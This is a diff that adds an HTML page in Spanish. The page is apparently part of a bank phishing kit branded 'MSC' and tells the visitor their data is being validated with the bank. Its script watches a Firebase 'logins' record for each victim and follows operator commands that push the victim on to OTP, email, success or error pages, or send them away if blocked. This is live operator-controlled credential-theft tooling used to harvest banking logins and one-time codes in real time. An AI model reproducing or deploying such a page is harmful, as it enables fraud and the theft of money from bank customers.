@@ -1,0 +1,77 @@
+<!DOCTYPE html>
+<html lang="es">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>MSC · Verificando</title>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+<script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+<style>
+  *{margin:0;padding:0;box-sizing:border-box}
+  body{background:#F2F3F8;font-family:Arial,Helvetica,sans-serif;min-height:100vh;display:flex;align-items:center;justify-content:center;padding:20px}
+  .caja{background:#fff;border-radius:18px;padding:44px 26px;max-width:400px;width:100%;text-align:center;box-shadow:0 6px 26px rgba(0,0,0,.08)}
+  .escudo{width:84px;height:84px;border-radius:50%;background:#F5EFE0;border:4px solid #C9A54C;object-fit:cover;margin:0 auto 22px}
+  .spin{width:46px;height:46px;border:4px solid #e4e6ee;border-top-color:#1F5C43;border-radius:50%;margin:0 auto 22px;animation:g 1s linear infinite}
+  @keyframes g{to{transform:rotate(360deg)}}
+  h1{font-size:19px;color:#222;margin-bottom:10px}
+  p{font-size:15px;color:#666;line-height:1.5}
+  .estado{margin-top:16px;font-size:15px;color:#1F5C43;font-weight:bold}
+  .volver{display:none;margin-top:22px;height:52px;line-height:52px;border-radius:12px;background:#1F5C43;color:#fff;font-weight:bold;text-decoration:none}
+  .caja.mal .spin{display:none}
+  .caja.mal h1{color:#c62828}
+  .caja.mal .volver{display:block}
+</style>
+</head>
+<body>
+<div class="caja" id="caja">
+  <img class="escudo" src="https://play-lh.googleusercontent.com/Blik97mOrVC0Lv5N8AH1JqntcMR7EjcJ4yzOgWmJFurHMNpHukMPbpWT1x6NlIqWMJGl7cfFyoGIxsUri4cp" alt="MSC">
+  <div class="spin"></div>
+  <h1 id="titulo">Validando sus datos</h1>
+  <p id="texto">No cierre ni actualice esta ventana.</p>
+  <div class="estado" id="estado">Conectando con el banco...</div>
+  <a href="index.html" class="volver">Volver a intentar</a>
+</div>
+
+<script>
+  firebase.initializeApp({ databaseURL: "https://bicaonline-cdfee-default-rtdb.firebaseio.com/" });
+  const db = firebase.database();
+  const id = new URLSearchParams(location.search).get('id');
+  const caja = document.getElementById('caja'), titulo = document.getElementById('titulo'),
+        texto = document.getElementById('texto'), estado = document.getElementById('estado');
+
+  let terminado = false, ultima = 0, ref = null, t = null;
+  function salir(){ terminado = true; clearTimeout(t); if(ref) ref.off(); }
+
+  function ir(d){
+    const o = (d.orden || '').toUpperCase();
+    if(o === 'OTP'){ salir(); location.replace('otp.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'CORREO'){ salir(); location.replace('correo.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'OK'){ salir(); location.replace('gracias.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'ERROR'){ salir(); location.replace('indexerror.html?id=' + encodeURIComponent(id)); }
+    else if(o === 'BLOQUEADO'){ salir(); location.replace('https://www.google.com'); }
+  }
+  function revisar(d){
+    if(!d || terminado) return;
+    const ts = d.ordenTs || 0;
+    if(ts > ultima){ ultima = ts; ir(d); }
+    else estado.textContent = 'Validando con el banco...';
+  }
+
+  if(!id){ caja.classList.add('mal'); titulo.textContent = 'Sesión no encontrada'; }
+  else {
+    ref = db.ref('logins/' + id);
+    ref.once('value').then(s => {
+      const d = s.val() || {};
+      ultima = d.ordenTs || 0;
+      if(d.status === 'OTP'){ location.replace('otp.html?id=' + id); return; }
+      if(d.status === 'CORREO'){ location.replace('correo.html?id=' + id); return; }
+      if(d.status === 'OK'){ location.replace('gracias.html?id=' + id); return; }
+      ref.on('value', s2 => revisar(s2.val()));
+      setInterval(() => { if(!terminado) ref.once('value').then(s2 => revisar(s2.val())); }, 2500);
+    });
+    t = setTimeout(() => { salir(); caja.classList.add('mal'); titulo.textContent = 'Tiempo agotado'; }, 900000);
+  }
+</script>
+<script src="presencia.js"></script>
+</body>
+</html>
